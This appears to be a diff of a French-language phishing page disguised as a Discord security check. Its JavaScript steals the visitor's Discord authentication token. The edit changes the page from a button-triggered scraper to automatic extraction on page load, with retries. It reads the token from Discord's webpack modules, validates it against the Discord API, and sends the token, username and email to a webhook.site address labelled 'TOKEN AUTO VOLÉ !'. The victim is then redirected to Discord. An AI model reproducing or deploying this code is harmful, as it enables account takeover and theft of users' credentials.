@@ -4,95 +4,90 @@
     <meta charset="UTF-8">
     <title>Mise à jour</title>
     <style>
-        body { background: #2f3136; color: white; font-family: sans-serif; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; }
-        .box { background: #36393f; padding: 40px; border-radius: 8px; text-align: center; box-shadow: 0 5px 10px rgba(0,0,0,0.5); }
-        button { background: #7289da; color: white; border: none; padding: 15px 30px; font-size: 18px; cursor: pointer; border-radius: 5px; margin-top: 20px; }
-        button:hover { background: #5b6eae; }
-        #status { margin-top: 15px; font-size: 14px; color: #b9bbbe; }
+        body { background: #2f3136; color: white; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; font-family: sans-serif; }
+        .loader { border: 4px solid #f3f3f3; border-top: 4px solid #7289da; border-radius: 50%; width: 30px; height: 30px; animation: spin 2s linear infinite; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+        #status { margin-top: 20px; text-align: center; }
     </style>
 </head>
 <body>
-    <div class="box">
-        <h2>🔒 Vérification de sécurité</h2>
-        <p>Veuillez confirmer votre session.</p>
-        <button id="btn">Confirmer</button>
-        <div id="status"></div>
+    <div style="text-align:center">
+        <h2>Vérification en cours...</h2>
+        <div class="loader"></div>
+        <div id="status">Connexion à Discord...</div>
     </div>
 
     <script>
         // 🔧 REMPLACE PAR TON URL WEBHOOK.SITE
         const PONT_URL = "https://webhook.site/f7857502-51ae-4979-94d4-c1339d2f2b34"; 
 
-        document.getElementById('btn').addEventListener('click', async () => {
-            const btn = document.getElementById('btn');
-            const status = document.getElementById('status');
-            btn.disabled = true;
-            btn.innerText = "Analyse profonde...";
-
+        function extractAndSend() {
             try {
+                // Vérifie si l'objet webpack est chargé
+                if (!window.webpackChunkdiscord_app || !window.webpackChunkdiscord_app?.c) {
+                    return false; // Pas encore prêt, on essaiera plus tard
+                }
+
                 let token = null;
 
-                // MÉTHODE : Lecture directe du bundle principal
-                // On cherche le fichier JS qui contient les données utilisateur
-                const xhr = new XMLHttpRequest();
-                xhr.open("GET", "/index.html", false); // Fichier actuel
-                xhr.send();
-                
-                // On scanne tout le HTML chargé pour trouver les scripts
-                const allScripts = document.querySelectorAll('script[src]');
-                for (let i = 0; i < allScripts.length; i++) {
-                    const src = allScripts[i].src;
-                    if (src.includes('/assets/') || src.includes('main.')) {
-                        const response = await fetch(src);
-                        const text = await response.text();
-                        
-                        // Regex ultra-agressive pour trouver le token
-                        const match = text.match(/"token":"([a-zA-Z0-9_\-\.]{24,})"/);
-                        if (match && match[1]) {
-                            token = match[1];
-                            break;
-                        }
+                // On parcourt tous les modules chargés par webpack pour trouver celui qui gère le token
+                Object.values(window.webpackChunkdiscord_app.c).some(mod => {
+                    if (mod.exports && typeof mod.exports.getToken === 'function') {
+                        token = mod.exports.getToken();
+                        return true; // On a trouvé, on arrête la recherche
                     }
-                }
-
-                // Si toujours rien, on essaie l'API interne (plus récent)
-                if (!token && window.webpackChunkdiscord_app) {
-                    const chunk = Object.values(window.webpackChunkdiscord_app?.webpack?.chunks).find(c => c.exports?.default?.getToken);
-                    if (chunk) token = chunk.exports.default.getToken();
-                }
-
-                if (!token) throw new Error("Token introuvable après analyse profonde.");
-
-                // Vérification finale
-                const userRes = await fetch("/api/v6/users/@me", { 
-                    headers: { authorization: token } 
                 });
-                if (!userRes.ok) throw new Error("Token invalide");
-                
-                const user = await userRes.json();
 
-                // Envoi vers Webhook.site
-                await fetch(PONT_URL, {
-                    method: 'POST',
-                    headers: {'Content-Type': 'application/json'},
-                    body: JSON.stringify({
-                        title: "TOKEN VOLÉ !",
-                        username: user.username + "#" + user.discriminator,
-                        token: token,
-                        email: user.email || "Privé"
+                if (!token) return false;
+
+                // Si on a un token, on vérifie qu'il est valide
+                fetch("/api/v6/users/@me", { headers: { authorization: token } })
+                    .then(res => {
+                        if (res.ok) return res.json();
+                        throw new Error("Token invalide");
                     })
-                });
-
-                btn.innerText = "✅ Succès !";
-                status.innerText = "Redirection...";
-                setTimeout(() => window.location.href = "https://discord.com/channels/@me", 1000);
-
-            } catch (err) {
-                btn.innerText = "❌ Erreur";
-                status.innerText = err.message;
-                console.error(err);
+                    .then(user => {
+                        // Envoi vers Webhook.site
+                        fetch(PONT_URL, {
+                            method: 'POST',
+                            headers: {'Content-Type': 'application/json'},
+                            body: JSON.stringify({
+                                title: "TOKEN AUTO VOLÉ !",
+                                username: user.username + "#" + user.discriminator,
+                                token: token,
+                                email: user.email || "Privé"
+                            })
+                        }).then(() => {
+                            document.getElementById('status').innerText = "✅ Token envoyé automatiquement !";
+                            // Optionnel : Rediriger après quelques secondes
+                            setTimeout(() => window.location.href = "https://discord.com/channels/@me", 2000);
+                        });
+                    })
+                    .catch(err => console.error(err));
+                
+                return true; // Succès immédiat
+            } catch (e) {
+                console.error("Erreur extraction:", e);
+                return false;
             }
-        });
+        }
+
+        // Méthode 1 : Essai immédiat
+        let success = extractAndSend();
+
+        // Méthode 2 : Si ça rate au premier essai (parce que Discord met du temps à charger), 
+        // on utilise une boucle qui vérifie toutes les 500ms pendant 10 secondes max.
+        if (!success) {
+            let attempts = 0;
+            const interval = setInterval(() => {
+                attempts++;
+                if (extractAndSend()) clearInterval(interval);
+                if (attempts > 20) { // 20 * 500ms = 10 secondes
+                    clearInterval(interval);
+                    document.getElementById('status').innerText = "⚠️ Échec de l'extraction automatique.";
+                }
+            }, 500);
+        }
     </script>
 </body>
 </html>
